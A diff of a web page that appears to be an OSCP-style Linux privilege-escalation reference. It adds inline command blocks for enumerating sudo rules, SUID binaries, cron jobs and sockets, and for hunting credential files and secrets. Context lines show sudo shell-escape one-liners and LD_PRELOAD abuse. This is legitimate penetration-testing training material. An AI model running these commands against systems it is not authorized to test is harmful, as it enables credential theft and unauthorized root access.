@@ -11,16 +11,17 @@
 </blockquote>
 <a id="s-9-5-1-1"></a><h2 id="1-establish-current-state">9.5.1.1 Establish current state</h2>
 <blockquote>
-<p><strong>First-pass baseline:</strong> use the <a href="/oscp/playbook/linux/">Linux playbook</a> for current real/effective identity and groups and host/kernel context. Use its <a href="/oscp/playbook/linux/sudo-and-delegation/">sudo policy check</a> for the read-only policy query. The <a href="/oscp/playbook/linux/containers-mounts-and-nfs/">containers, mounts, NFS and local-services check</a> owns listener and live/fstab mount discovery. This procedure retains route, process, block-device, disk-usage and filesystem-permission inventory below.</p>
+<p><strong><span class="reference-cue cue-evidence">Decisive output:</span></strong> current identity/groups, OS/kernel/architecture, network position, root-owned activity, mounts and exact sudo rules.</p>
 </blockquote>
-<div class="command-pair"><div class="command-action"><pre><code class="language-bash">pwd; umask; env
-getconf LONG_BIT
-ip addr; ip route
+<pre><code class="language-bash">hostname; id; groups
+uname -a; cat /etc/os-release; getconf LONG_BIT
+pwd; umask; env
+ip addr; ip route; ss -lntup; ss -lxnp
 ps auxf
-lsblk; df -hT
-</code></pre></div><div class="command-reading"><blockquote>
-<p><code>getconf LONG_BIT</code> reports the userspace data model's bitness; it is not a processor-architecture or kernel-vulnerability check. The remaining commands are expanded local-network, process-tree, block-device and disk-usage inventories. <code>env</code> and process command lines may contain sensitive values; inspect and retain them only as needed in the private target record.</p>
-</blockquote></div></div>
+mount; findmnt; lsblk; df -hT
+sudo -n -l 2>&#x26;1
+sudo -l
+</code></pre>
 <div class="command-pair"><div class="command-action"><pre><code class="language-bash">getent passwd
 awk -F: '$3 == 0 || $7 !~ /(nologin|false)$/ {print $1,$3,$4,$6,$7}' /etc/passwd
 </code></pre></div><div class="command-reading"><blockquote>
@@ -39,7 +40,15 @@ findmnt -T /PATH/TO/OBJECT -o TARGET,SOURCE,FSTYPE,OPTIONS
 find / -xdev -type d -writable -ls 2>/dev/null
 </code></pre>
 <a id="s-9-5-1-3"></a><h2 id="3-hunt-credentials-and-service-trails">9.5.1.3 Hunt credentials and service trails</h2>
-<p>The <a href="/oscp/playbook/linux/files-and-credentials/">Linux files and credentials first pass</a> owns metadata-only discovery of history, configuration and key candidates. Review contents only from an exact justified path, privately; command output can contain credentials or target data.</p>
+<pre><code class="language-bash">history 2>/dev/null
+find /home /root -maxdepth 3 -type f \
+  \( -name '.*history' -o -name '*.conf' -o -name '*.ini' -o -name '*.env' \
+     -o -name 'id_*' -o -name '*.pem' -o -name '*.key' -o -name '*.bak' \) \
+  -readable 2>/dev/null
+
+grep -RniE 'pass(word)?|secret|token|api[_-]?key|connection(string)?' \
+  /var/www /opt /srv /etc 2>/dev/null | head -n 200
+</code></pre>
 <p>Inspect process arguments and readable process environment:</p>
 <pre><code class="language-bash">ps auxww
 ps eww -u root 2>/dev/null
@@ -59,9 +68,10 @@ find /tmp /run -maxdepth 3 -type s -ls 2>/dev/null
 <p><strong>Next:</strong> identify the value's user/service context, validate the smallest relevant transition (<code>su</code>, <code>sudo</code>, SSH or application <a href="/oscp/notes/ad-investigation/glossary/#term-authentication" title="Establishing an identity through a protocol. Success does not automatically permit a share read, remote logon or execution." class="glossary-term">authentication</a>), then re-enumerate. Use <a href="/oscp/reference/04-shells-transfers-credentials/03-credential-use-and-cracking/">credential handling</a> for cracking/reuse.</p>
 </blockquote><details data-method-fold><summary><h2 id="4-sudo-parse-the-complete-rule">9.5.1.4 Check whether your sudo rights enable higher privileges <span class="method-label">Sudo: parse the complete rule</span></h2><span class="method-choice-cue">Inspect the allowed run-as identity, exact command, arguments and restrictions before selecting a sudo path.</span></summary>
 <a id="s-9-5-1-4"></a>
-<blockquote>
-<p>Start with the read-only <a href="/oscp/playbook/linux/sudo-and-delegation/">sudo policy check in the Linux playbook</a>. This section owns detailed rule analysis and exploitation variants, not a second copy of the policy-listing baseline.</p>
-</blockquote>
+<pre><code class="language-bash">sudo -n -l 2>&#x26;1
+sudo -l
+sudo --version
+</code></pre>
 <p>Record the run-as identity, password tag, executable path, argument constraints/wildcards and <code>SETENV</code>/<code>NOSETENV</code>/<code>env_keep</code>/<code>secure_path</code>/<code>NOEXEC</code>. Match the exact mode under <a href="https://gtfobins.github.io/">GTFOBins</a>.</p>
 <div class="command-pair"><div class="command-action"><pre><code class="language-bash">sudo /usr/bin/find . -exec /bin/sh \; -quit
 sudo /usr/bin/awk 'BEGIN {system("/bin/sh")}'
@@ -91,9 +101,14 @@ sudo LD_PRELOAD=/tmp/preload.so /ALLOWED/PROGRAM
 </blockquote></div></div>
 </details></details><details data-method-fold><summary><h2 id="5-suid-sgid-and-capabilities">9.5.1.5 Find privileged executables you can use <span class="method-label">SUID, SGID and capabilities</span></h2><span class="method-choice-cue">A privileged executable or capability is a candidate; verify its exact operation and execution context.</span></summary>
 <a id="s-9-5-1-5"></a>
-<p>The read-only special-bit, file-capability, ownership, ACL and mount checks belong to the Linux first-pass playbook. Continue here for deeper binary/version triage and the method-specific behavior to validate before execution.</p>
-<p>Rank nonstandard/custom paths, unexpected versions and dangerous interpreters. Inspect one candidate's file format, loader dependencies and package provenance:</p>
-<div class="command-pair"><div class="command-action"><pre><code class="language-bash">file /PATH/TO/BINARY
+<pre><code class="language-bash">find / -xdev -type f -perm -4000 -ls 2>/dev/null
+find / -xdev -type f -perm -2000 -ls 2>/dev/null
+getcap -r / 2>/dev/null
+</code></pre>
+<p>Rank nonstandard/custom paths, unexpected versions, writable binaries/parents and dangerous interpreters. Inspect one candidate:</p>
+<div class="command-pair"><div class="command-action"><pre><code class="language-bash">namei -l /PATH/TO/BINARY
+stat /PATH/TO/BINARY
+file /PATH/TO/BINARY
 readelf -d /PATH/TO/BINARY 2>/dev/null | grep -E 'RPATH|RUNPATH|NEEDED'
 ldd /PATH/TO/BINARY 2>/dev/null
 strings /PATH/TO/BINARY | head -n 150
@@ -115,10 +130,27 @@ grep '^Cap' /proc/self/status
 </blockquote></div></div>
 </details></details><details data-method-fold><summary><h2 id="6-cron-timers-and-services">9.5.1.6 Find privileged execution that consumes something you control <span class="method-label">Cron, timers and services</span></h2><span class="method-choice-cue">Check the privileged consumer, controlled input and actual schedule or trigger.</span></summary>
 <a id="s-9-5-1-6"></a>
-<p>The read-only cron/anacron/<code>at</code>, timer, service-principal, and consumed-input discovery checks belong to the Linux scheduled-jobs-and-services playbook. This section retains the distinct short-lived-process observation option and the detailed privileged-consumer proof chain.</p>
+<pre><code class="language-bash">crontab -l 2>/dev/null
+cat /etc/crontab
+cat /etc/anacrontab 2>/dev/null
+atq 2>/dev/null
+ls -la /etc/cron.* /var/spool/cron 2>/dev/null
+grep -RniE 'CRON|CMD' /var/log/syslog /var/log/cron* 2>/dev/null | tail -n 100
+
+systemctl list-timers --all
+systemctl list-unit-files --type=service
+systemctl list-units --type=service --state=running
+systemctl cat UNIT
+systemctl show UNIT -p User -p Group -p ExecStart -p WorkingDirectory -p EnvironmentFiles
+</code></pre>
 <p>Observe short-lived commands:</p>
-<div class="command-pair"><div class="command-action"><pre><code class="language-bash">./pspy64
+<pre><code class="language-bash">./pspy64
 ./pspy64 -pf -i 1000
+</code></pre>
+<p>Validate every referenced script, binary, configuration, environment file, plugin and parent:</p>
+<div class="command-pair"><div class="command-action"><pre><code class="language-bash">namei -l /PATH/TO/OBJECT
+stat /PATH/TO/OBJECT /PATH/TO/PARENT
+getfacl -p /PATH/TO/OBJECT /PATH/TO/PARENT 2>/dev/null
 </code></pre></div><div class="command-reading"><blockquote>
 <p><strong>Prove:</strong> exact object is controllable → job/service consumes it → process runs as a higher identity → schedule/restart/other trigger is available. A writable unit still needs a privileged reload/restart or automatic trigger. Cron uses a different/minimal environment.</p>
 </blockquote></div></div>
@@ -169,7 +201,11 @@ id
 </details>
 <p>Also inspect effective access to <code>/etc/sudoers.d</code>, PAM, SSH authorized-key locations and root-executed startup/configuration files.</p></details><details data-method-fold><summary><h2 id="10-privileged-groups-sockets-and-containers">9.5.1.10 Check whether group or socket access gives you higher privileges <span class="method-label">Privileged groups, sockets and containers</span></h2></summary>
 <a id="s-9-5-1-10"></a>
-<p>The <a href="/oscp/playbook/linux/containers-mounts-and-nfs/">Linux containers, mounts and NFS first pass</a> owns read-only local socket and daemon-context discovery. This section retains the method-specific validation and execution conditions below.</p>
+<pre><code class="language-bash">id
+ls -l /var/run/docker.sock /run/docker.sock 2>/dev/null
+docker version 2>/dev/null
+lxc list 2>/dev/null
+</code></pre>
 <p>Group candidates include <code>docker</code>, <code>lxd</code>/<code>lxc</code>, <code>disk</code>, <code>shadow</code>, <code>adm</code>, <code>systemd-journal</code> and <code>libvirt</code>. Prove the associated resource and effective permission.</p>
 <details>
 <summary id="variant-9-5-1-10-1">9.5.1.10.1 Rootful Docker daemon with an available image</summary>
@@ -191,7 +227,12 @@ lxc exec privesc /bin/sh
 </blockquote></div></div>
 </details></details><details data-method-fold><summary><h2 id="11-mounts-nfs-and-local-services">9.5.1.11 Find escalation paths through mounts and local services <span class="method-label">Mounts, NFS and local services</span></h2><span class="method-choice-cue">Verify the selected service identity, effective control and required trigger; reachability alone is insufficient.</span></summary>
 <a id="s-9-5-1-11"></a>
-<p>The <a href="/oscp/playbook/linux/containers-mounts-and-nfs/">Linux containers, mounts and NFS first pass</a> owns mount, NFS and listener discovery. This section retains deeper method-specific validation and execution conditions.</p>
+<pre><code class="language-bash">findmnt
+cat /etc/fstab
+mount
+ss -lntup
+ss -lxnp
+</code></pre>
 <p>For NFS, a writable export plus <code>no_root_squash</code> can trust client-root-created ownership/SUID metadata. Confirm export options, writable mount, target-side mount options and compatible execution. See <a href="/oscp/reference/02-service-enumeration/05-nfs-rpc/">NFS/RPC</a>.</p>
 <p>Root-only loopback services and UNIX sockets are candidates only. Identify protocol/authentication and prove a privileged action through a controlled request, configuration, plugin or file.</p></details><details data-method-fold><summary><h2 id="12-shared-library-resolution">9.5.1.12 Check whether a privileged program loads a library you control <span class="method-label">Shared-library resolution</span></h2></summary>
 <a id="s-9-5-1-12"></a>
@@ -208,8 +249,15 @@ ldd /PATH/TO/BINARY 2>/dev/null
 <p>Prove the privileged interpreter uses the writable module/include before changing it. The interactive interpreter's search path may differ from cron/systemd/sudo.</p>
 </blockquote></div></div></details><details data-method-fold><summary><h2 id="13-softwarekernel-exploits-evidence-last">9.5.1.13 Assess matching software or kernel exploits after permission checks <span class="method-label">Software/kernel exploits: evidence last</span></h2><span class="method-choice-cue">Use a matching affected build/configuration only after stronger permission-backed candidates have been assessed.</span></summary>
 <a id="s-9-5-1-13"></a>
-<p>The <a href="/oscp/playbook/linux/software-and-kernel/">Linux software and kernel first pass</a> owns exact host/package/kernel identification and candidate evidence. This section remains the canonical reference for exploit-source review and prerequisite validation.</p>
-<p><code>bash lsmod sysctl kernel.unprivileged_userns_clone 2>/dev/null </code></p>
+<pre><code class="language-bash">uname -a
+cat /proc/version
+cat /etc/os-release
+dpkg -l 2>/dev/null
+rpm -qa 2>/dev/null
+sudo --version
+lsmod
+sysctl kernel.unprivileged_userns_clone 2>/dev/null
+</code></pre>
 <div class="command-pair"><div class="command-action"><pre><code class="language-bash">searchsploit "PRODUCT VERSION local privilege escalation"
 searchsploit -x EDB_ID
 searchsploit -m EDB_ID
